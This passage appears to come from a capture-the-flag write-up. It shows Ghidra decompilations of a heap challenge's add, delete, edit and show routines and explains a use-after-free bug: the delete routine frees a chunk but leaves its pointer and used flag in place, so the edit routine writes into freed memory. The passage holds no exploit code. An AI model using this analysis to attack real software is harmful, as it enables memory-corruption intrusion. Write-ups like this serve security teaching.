style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">__size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">      puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Invalid size."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">    }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">      __buf </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> malloc</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">__size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">      if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#241F19;--shiki-dark:#D9D4C8">__buf </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">==</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)</span><span style="color:#A33218;--shiki-dark:#E0836C">0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">        puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Allocation failed."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">      }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">        *(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> **)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040c0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> =</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> __buf</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">        *(</span><span style="color:#A33218;--shiki-dark:#E0836C">size_t</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040c8 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> =</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> __size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">        *(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">undefined4 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040d0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> =</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">        printf</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Content: "</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">        read</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">__buf</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">__size</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">        puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Added."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">      }</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">    }</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Slot already in use."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#241F19;--shiki-dark:#D9D4C8">lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">!=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> __stack_chk_fail</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">}</span></span></code></pre></div>
+<p><code>add</code> refuses a slot with <code>used != 0</code>, accepts sizes from <code>0x10</code> to <code>0x500</code>, stores the pointer and requested size, sets <code>used = 1</code>, and then reads exactly <code>size</code> bytes into the heap chunk.</p>
+<div class="code" data-lang="c"><div class="code-cap"><span>c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#776851;--shiki-light-font-style:italic;--shiki-dark:#7D8796;--shiki-dark-font-style:italic">/* Ghidra decompilation of FUN_0040180b — delete */</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_0040180b</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> lVar1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  int</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> iVar2</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> in_FS_OFFSET</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_00401439</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ((</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">&#x3C;</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ||</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (*(</span><span style="color:#A33218;--shiki-dark:#E0836C">int</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040d0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ==</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Invalid index."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    free</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(*(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> **)(&#x26;</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">DAT_004040c0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">));</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Deleted."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#241F19;--shiki-dark:#D9D4C8">lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">!=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> __stack_chk_fail</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">}</span></span></code></pre></div>
+<p>This is the bug. <code>free</code> runs, but <code>used</code> stays <code>1</code> and the pointer stays in the table. The file offsets match the runtime table: <code>0x4040c0</code> and <code>0x4040d0</code> in Ghidra are the same addresses shown by GDB, with no image-base shift.</p>
+<div class="code" data-lang="c"><div class="code-cap"><span>c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#776851;--shiki-light-font-style:italic;--shiki-dark:#7D8796;--shiki-dark-font-style:italic">/* Ghidra decompilation of FUN_0040163e — edit */</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_0040163e</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> lVar1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  int</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> iVar2</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> in_FS_OFFSET</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_00401439</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ((</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">&#x3C;</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ||</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (*(</span><span style="color:#A33218;--shiki-dark:#E0836C">int</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040d0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ==</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Invalid index."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    printf</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Content: "</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    read</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,*(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> **)(&#x26;</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">DAT_004040c0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">),</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">         *(</span><span style="color:#A33218;--shiki-dark:#E0836C">size_t</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">DAT_004040c8 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">));</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Edited."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#241F19;--shiki-dark:#D9D4C8">lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">!=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> __stack_chk_fail</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">}</span></span></code></pre></div>
+<p><code>edit</code> trusts the stored size and writes to the stored pointer. After <code>delete</code>, both still describe the freed chunk, so this becomes a write into freed memory.</p>
+<div class="code" data-lang="c"><div class="code-cap"><span>c</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="shiki shiki-themes w6rst-light w6rst-dark" style="background-color:#f4ecd9;--shiki-dark-bg:#14171c;color:#241f19;--shiki-dark:#d9d4c8" tabindex="0"><code><span class="line"><span style="color:#776851;--shiki-light-font-style:italic;--shiki-dark:#7D8796;--shiki-dark-font-style:italic">/* Ghidra decompilation of FUN_00401727 — show */</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_00401727</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> lVar1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  int</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> iVar2</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  long</span><span style="color:#241F19;--shiki-dark:#D9D4C8"> in_FS_OFFSET</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">;</span></span>
+<span class="line"></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  lVar1 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *(</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(</span><span style="color:#241F19;--shiki-dark:#D9D4C8">in_FS_OFFSET </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">28</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#241F19;--shiki-dark:#D9D4C8">  iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">=</span><span style="color:#2C5373;--shiki-dark:#8AB4D4"> FUN_00401439</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">();</span></span>
+<span class="line"><span style="color:#A33218;--shiki-dark:#E0836C">  if</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ((</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">&#x3C;</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ||</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (*(</span><span style="color:#A33218;--shiki-dark:#E0836C">int</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> *)(&#x26;</span><span style="color:#241F19;--shiki-dark:#D9D4C8">DAT_004040d0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#241F19;--shiki-dark:#D9D4C8">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> ==</span><span style="color:#7A5408;--shiki-dark:#D9B26A"> 0</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">))</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    puts</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Invalid index."</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#6A5C49;--shiki-dark:#97A0AE">  }</span><span style="color:#A33218;--shiki-dark:#E0836C"> else</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> {</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    printf</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#2A6450;--shiki-dark:#96BFA4">"Content: "</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">);</span></span>
+<span class="line"><span style="color:#2C5373;--shiki-dark:#8AB4D4">    write</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">(</span><span style="color:#7A5408;--shiki-dark:#D9B26A">1</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">,*(</span><span style="color:#A33218;--shiki-dark:#E0836C">void</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> **)(&#x26;</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">DAT_004040c0 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">+</span><span style="color:#6A5C49;--shiki-dark:#97A0AE"> (</span><span style="color:#A33218;--shiki-dark:#E0836C">long</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">)</span><span style="color:#2C5373;--shiki-dark:#8AB4D4">iVar2 </span><span style="color:#6A5C49;--shiki-dark:#97A0AE">*</span><span style="color:#A33218;--shiki-dark:#E0836C"> 0x</span><span style="color:#7A5408;--shiki-dark:#D9B26A">18</span><span style="color:#6A5C49;--shiki-dark:#97A0AE">),</span></span>
